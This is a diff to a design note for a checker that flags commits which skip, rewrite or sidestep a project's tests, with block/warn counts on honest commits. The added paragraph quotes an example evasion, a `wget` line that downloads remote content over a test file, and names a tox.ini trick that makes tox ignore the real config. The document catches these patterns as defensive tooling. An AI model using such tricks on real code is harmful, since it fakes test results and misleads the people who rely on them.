@@ -52,6 +52,10 @@ helper through an `if`, an `append` or another helper; a new tox or pixi config 
 workflow swapped; a version that picks the tests (`tests/py312`); an added line that rewrites a test file; and `err::` in a warning filter. The
 helper rule is now much simpler: the code up to the last skip must be the same. That cost 3 honest commits (145 to 148).
 
+A second look found two more, closed the same way: a new `tox.ini` without a tox section (even an empty one makes tox ignore the config beside it),
+and a line that only mentions a test runner (`wget -O tests/test_pay.py https://x.org/pytest`). Now only a known launcher such as `uv run` may
+stand before the runner. The 201 honest commits blocked before give the same result: 148 block, 53 warn.
+
 ## Decisions (and why)
 
 - **A new `ignore` beside `error` keeps blocking.** A first version let one with a specific message warn, which cleared 7 more honest commits. But
